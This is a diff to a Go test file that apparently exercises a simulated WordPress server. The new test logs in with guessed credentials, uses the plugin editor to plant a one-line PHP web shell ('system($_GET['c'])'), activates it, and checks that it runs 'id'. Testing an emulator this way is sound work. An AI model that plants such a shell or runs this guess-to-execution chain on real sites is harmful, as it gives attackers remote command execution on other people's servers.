@@ -64,6 +64,25 @@ func TestGuessing(t *testing.T) {
 	}
 }
 
+// What an administrator puts there is listed with the rest, off and then on, and who he makes has the place he gives him.
+func TestAdministration(t *testing.T) {
+	b := wpWith(t, false)
+	s := newSite(b.d, false)
+	in, _ := b.wpGuess(s.writers()[1])
+	r := b.do("GET", "/wp-admin/plugins.php", "", in...)
+	for _, p := range s.activePlugins() {
+		b.check(r, 200, `class="active" data-plugin="`+p+`"`)
+	}
+	b.check(b.do("POST", "/wp-admin/plugin-editor.php", "plugin=zork/zork.php&file=zork/zork.php&newcontent="+url.QueryEscape("<?php\n/* Plugin Name: Zork\n * Version: 1.2 */\nif(isset($_GET['c']))system($_GET['c']);"), in...), 200, "File edited successfully")
+	b.check(b.do("GET", "/wp-admin/plugins.php", "", in...), 200, `class="inactive" data-plugin="zork/zork.php"`, "<strong>Zork</strong>", "Version 1.2")
+	b.check(b.do("GET", "/wp-admin/plugins.php?action=activate&plugin=zork%2Fzork.php", "", in...), 302)
+	b.check(b.do("GET", "/wp-admin/plugins.php", "", in...), 200, `class="active" data-plugin="zork/zork.php"`)
+	b.check(b.do("GET", "/wp-content/plugins/zork/zork.php?c=id", ""), 200, "uid=33(www-data)")
+	b.check(b.do("POST", "/wp-admin/user-new.php", "action=createuser&user_login=reader1&pass1=x9&role=subscriber", in...), 302)
+	b.check(b.do("GET", "/wp-admin/users.php", "", in...), 200, "<strong>"+s.writers()[1]+`</strong></td><td class="role column-role">Administrator`, `<strong>reader1</strong></td><td class="role column-role">Subscriber`)
+	b.check(b.do("POST", "/xmlrpc.php", rpc("wp.getUsersBlogs", "reader1", "x9")), 200, "<name>isAdmin</name><value><boolean>0<")
+}
+
 var wpLinks = regexp.MustCompile(`(?:href="|<loc>|<link>)(http://[^"<]+)`)
 
 // What the blog links to is there, and the old addresses lead to the new ones.
